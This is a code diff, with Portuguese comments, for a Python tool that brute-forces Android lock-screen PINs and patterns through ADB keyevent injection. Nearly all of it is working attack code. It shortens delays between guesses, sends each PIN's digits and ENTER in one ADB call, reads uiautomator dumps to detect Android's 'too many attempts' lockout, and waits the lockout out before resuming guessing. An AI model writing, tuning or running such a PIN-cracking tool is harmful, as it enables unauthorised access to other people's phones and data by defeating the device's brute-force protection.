@@ -45,8 +45,9 @@ class CrackResult:
 @dataclass
 class Profile:
     name: str = "Padrao"
-    delay_between_keys: float = 0.25
-    delay_before_each_pin: float = 0.25
+    delay_between_keys: float = 0.08
+    delay_before_each_pin: float = 0.08
+    digit_delay: float = 0.05
     cooldown_after_attempts: int = 5
     cooldown_seconds: int = 30
     cooldown_seconds_late: int = 60
@@ -56,10 +57,17 @@ class Profile:
 
 PROFILES = {
     "Padrao": Profile("Padrao"),
-    "Samsung": Profile("Samsung", delay_between_keys=0.35, cooldown_after_attempts=5, cooldown_seconds=30),
-    "Xiaomi": Profile("Xiaomi", delay_between_keys=0.3, cooldown_after_attempts=5, cooldown_seconds=30),
-    "Motorola": Profile("Motorola", delay_between_keys=0.25, cooldown_after_attempts=5, cooldown_seconds=30),
+    "Samsung": Profile("Samsung", delay_between_keys=0.12, digit_delay=0.07),
+    "Xiaomi": Profile("Xiaomi", delay_between_keys=0.1, digit_delay=0.06),
+    "Motorola": Profile("Motorola", delay_between_keys=0.08, digit_delay=0.05),
 }
+
+LOCKOUT_MARKERS = (
+    "segundos", "second", "minut", "aguarde", "aguard", "wait a", "waiting",
+    "moment", "mais tarde", "later", "demasiad", "too many", "bloquead",
+    "tente novamente em", "try again in", "espera de", "tempo de espera",
+    "wait until", "esperar", "aguarde",
+)
 
 
 def load_pin_list(length: int) -> List[str]:
@@ -143,13 +151,20 @@ class Cracker:
 
         self._emit("info", f"A preparar ({mode}) em {device.brand} {device.model}...")
         self.adb.wake(serial)
-        time.sleep(1.0)
+        time.sleep(0.4)
 
         if mode == "pin":
-            self.adb.dismiss_keyguard(serial)
-            time.sleep(0.5)
+            # Abre o bouncer uma vez para detetar lockout inicial do Android
+            w, h = self._screen_wh(serial)
+            x = w // 2
+            self.adb.swipe(serial, x, int(h * 0.99), x, int(h * 0.46), 120)
+            time.sleep(0.3)
+            visible, lockout, raw = self._read_ui(serial)
+            if lockout:
+                self._wait_lockout(serial, raw)
 
         i = 0
+        wrong_count = 0
         while i < len(items) and not self._stop.is_set():
             item = items[i]
 
@@ -165,7 +180,7 @@ class Cracker:
                     if match and match.state == "device":
                         self._emit("info", "Telemóvel reconectado. A retomar...")
                         self.adb.wake(serial)
-                        time.sleep(1)
+                        time.sleep(0.5)
                         break
                 else:
                     if self._stop.is_set():
@@ -175,31 +190,6 @@ class Cracker:
                     return
                 continue
 
-            cd = self._cooldown_for(attempts, profile)
-            if cd > 0 and attempts > 0:
-                self.progress.status = f"cooldown {int(cd)}s"
-                self._emit("info", f"Espera de {int(cd)}s (bloqueio Android apos {attempts} tentativas)...")
-                end = time.time() + cd
-                while time.time() < end and not self._stop.is_set():
-                    self.progress.cooldown_remaining = max(0.0, end - time.time())
-                    remaining = int(end - time.time())
-                    if remaining > 0 and remaining % 5 == 0:
-                        try:
-                            self.adb.wake(serial) if remaining % 10 == 0 else None
-                        except Exception:
-                            pass
-                        time.sleep(1)
-                    else:
-                        time.sleep(0.5)
-                self.progress.cooldown_remaining = 0.0
-                if self._stop.is_set():
-                    break
-                self.adb.wake(serial)
-                time.sleep(0.5)
-                if mode == "pin":
-                    self.adb.dismiss_keyguard(serial)
-                    time.sleep(0.3)
-
             self.progress.status = "a tentar"
             self.progress.current = item
             self.progress.attempts = attempts
@@ -207,7 +197,10 @@ class Cracker:
             self.progress.total = len(items)
 
             if mode == "pin":
-                ok = self._try_pin(serial, item, profile)
+                # Nas primeiras tentativas nao ha lockout - poupa o dump uiautomator (~2.7s).
+                # Verificacao obrigatoria a partir da5a falha e de5 em5 tentativas (rede de seguranca).
+                check_lock = wrong_count >= 4 or (attempts > 0 and attempts % 5 == 0)
+                ok = self._try_pin(serial, item, profile, check_lockout=check_lock)
             else:
                 ok = self._try_pattern(serial, item)
 
@@ -221,29 +214,29 @@ class Cracker:
                     self.result = CrackResult(False, None, "Demasiados erros de comunicação ADB.", attempts)
                     self._emit("error", self.result.message)
                     return
-                time.sleep(1)
+                time.sleep(0.5)
                 continue
             fail_count = 0
 
             self._emit("try", f"Tentativa {attempts}/{len(items)}: {item}")
             time.sleep(profile.delay_between_keys)
 
-            state = self.adb.keyguard_state(serial)
-            if state is False:
-                time.sleep(0.7)
-                state2 = self.adb.keyguard_state(serial)
-                _, trust = self.adb.shell(serial, "dumpsys trust")
-                unlocked = state2 is False and "deviceLocked=0" in trust
-                if unlocked:
+            locked, confirmed = self.adb.unlock_check_fast(serial)
+            if confirmed:
+                time.sleep(0.3)
+                locked2, confirmed2 = self.adb.unlock_check_fast(serial)
+                if confirmed2:
                     self.result = CrackResult(True, item, f"Desbloqueado! PIN/Padrão: {item}", attempts)
                     self.progress.status = "sucesso"
                     self._emit("success", self.result.message)
                     return
-                state = state2
-            if state is True:
+                locked = locked2
+            if locked is True:
                 locked_streak = 0
+                wrong_count += 1
             else:
                 locked_streak += 1
+                wrong_count = 0
 
             i += 1
 
@@ -256,46 +249,127 @@ class Cracker:
             self.progress.status = "terminado"
             self._emit("error", self.result.message)
 
+    def _read_ui(self, serial: str):
+        """Devolve (bouncer_visivel, bloqueio_ativo, texto) - dump+cat numa unica chamada."""
+        code, out = self.adb.shell(
+            serial, "uiautomator dump /sdcard/_ui.xml && cat /sdcard/_ui.xml"
+        )
+        if code != 0 or not out:
+            return False, False, ""
+        # remove a linha de sucesso do dump, fica so o XML
+        xml = out.split("\n", 1)[1] if out.startswith("UI hierchary") else out
+        low = xml.lower()
+        visible = any(
+            m in low
+            for m in (
+                "keyguard_pin", "lock_digital_view", "keyguard_password_view",
+                "keyguard_pattern_view", "simplesixlockview",
+            )
+        )
+        lockout = any(m in low for m in LOCKOUT_MARKERS)
+        return visible, lockout, xml
+
+    def _parse_lockout_wait(self, raw: str) -> float:
+        m = re.search(r"(\d+)\s*(?:segundo|second|s\b)", raw, re.IGNORECASE)
+        if m:
+            return min(float(m.group(1)) + 1.0, 65.0)
+        m = re.search(r"(\d+)\s*min", raw, re.IGNORECASE)
+        if m:
+            return min(float(m.group(1)) * 60.0 + 1.0, 120.0)
+        return 5.0
+
     def _bouncer_visible(self, serial: str) -> bool:
-        code, _ = self.adb.shell(serial, "uiautomator dump /sdcard/_ui.xml")
-        if code != 0:
-            return False
-        code, out = self.adb.shell(serial, "cat /sdcard/_ui.xml")
-        self.adb.shell(serial, "rm /sdcard/_ui.xml")
-        if not out:
-            return False
-        return ("keyguard_pin" in out or "lock_digital_view" in out
-                or "keyguard_password_view" in out or "keyguard_pattern_view" in out
-                or "SimpleSixLockView" in out)
+        visible, _, _ = self._read_ui(serial)
+        return visible
 
     def _show_pin_pad(self, serial: str):
-        w, h = self.adb.screen_size(serial)
+        w, h = self._screen_wh(serial)
         x = w // 2
-        for i in range(4):
+        for _ in range(3):
             if self._bouncer_visible(serial):
                 return True
-            y_start = int(h * (0.99 - 0.0 * i))
-            self.adb.swipe(serial, x, y_start, x, int(h * 0.46), 150)
-            time.sleep(0.55)
+            self.adb.swipe(serial, x, int(h * 0.99), x, int(h * 0.46), 120)
+            time.sleep(0.3)
         return self._bouncer_visible(serial)
 
-    def _try_pin(self, serial: str, pin: str, profile: Profile) -> bool:
-        self.adb.keyevent(serial, 4)  # BACK - fecha popups/erros
-        time.sleep(0.12)
-        self.adb.keyevent(serial, 224)  # wake
-        time.sleep(0.35)
-        if not self._show_pin_pad(serial):
+    def _screen_wh(self, serial: str) -> tuple:
+        if not hasattr(self, "_wh_cache") or self._wh_cache is None:
+            self._wh_cache = self.adb.screen_size(serial)
+        return self._wh_cache
+
+    def _screen_awake(self, serial: str) -> bool:
+        code, out = self.adb.shell(serial, "dumpsys power | grep -E 'mWakefulness=|Display Power'")
+        if code != 0 or not out:
+            return True
+        return "Awake" in out or "state=ON" in out
+
+    def _wait_lockout(self, serial: str, raw: str) -> bool:
+        """Espera o bloqueio temporario do Android terminar. Devolve True se limpo."""
+        waited = 0.0
+        w, h = self._screen_wh(serial)
+        x = w // 2
+        while waited < 150 and not self._stop.is_set():
+            if waited > 0:
+                _, lockout, raw = self._read_ui(serial)
+                if not lockout:
+                    return True
+            wait = self._parse_lockout_wait(raw or "")
+            self.progress.cooldown_remaining = wait
+            self.progress.status = f"bloqueio Android - espera {int(wait)}s"
+            self._emit("info", f"Bloqueio temporário do Android - a esperar {int(wait)}s...")
+            end = time.time() + wait
+            while time.time() < end and not self._stop.is_set():
+                self.progress.cooldown_remaining = max(0.0, end - time.time())
+                time.sleep(0.5)
+            self.progress.cooldown_remaining = 0.0
+            waited += wait
+            if self._stop.is_set():
+                return False
+            self.adb.shell_args(serial, ["input", "keyevent", "224"])
+            time.sleep(0.2)
+            self.adb.swipe(serial, x, int(h * 0.99), x, int(h * 0.46), 120)
+            time.sleep(0.25)
+        return False
+
+    def _try_pin(self, serial: str, pin: str, profile: Profile, check_lockout: bool = False) -> bool:
+        digits = [7 + int(ch) for ch in pin if ch.isdigit()]
+        if not digits:
             return False
-        for ch in pin:
-            if not ch.isdigit():
-                continue
-            code, _ = self.adb.keyevent(serial, 7 + int(ch))  # KEYCODE_0=7 ... KEYCODE_9=16
+
+        # Evita keyevent de wake se o ecra ja esta ligado (~0.9s poupados)
+        if not self._screen_awake(serial):
+            code, _ = self.adb.shell_args(serial, ["input", "keyevent", "4", "224"])
             if code != 0:
                 return False
-            time.sleep(0.12)
-        time.sleep(profile.delay_before_each_pin)
-        code, _ = self.adb.keyevent(serial, 66)  # ENTER
-        return code == 0
+            time.sleep(0.15)
+
+        w, h = self._screen_wh(serial)
+        x = w // 2
+        self.adb.swipe(serial, x, int(h * 0.99), x, int(h * 0.46), 120)
+        time.sleep(0.25)
+
+        if check_lockout:
+            visible, lockout, raw = self._read_ui(serial)
+            if lockout:
+                if not self._wait_lockout(serial, raw):
+                    return False
+                visible, lockout, raw = self._read_ui(serial)
+                if lockout:
+                    return False
+            if not visible:
+                # tenta de novo abrir o bouncer
+                self.adb.swipe(serial, x, int(h * 0.99), x, int(h * 0.46), 120)
+                time.sleep(0.3)
+                visible, lockout, raw = self._read_ui(serial)
+                if not visible or lockout:
+                    return False
+
+        # digitos + ENTER numa unica chamada ADB
+        code, _ = self.adb.input_keyevents(serial, digits + [66])
+        if code != 0:
+            return False
+        time.sleep(profile.digit_delay + profile.delay_before_each_pin)
+        return True
 
     def _try_pattern(self, serial: str, pattern: str) -> bool:
         self.adb.keyevent(serial, 224)
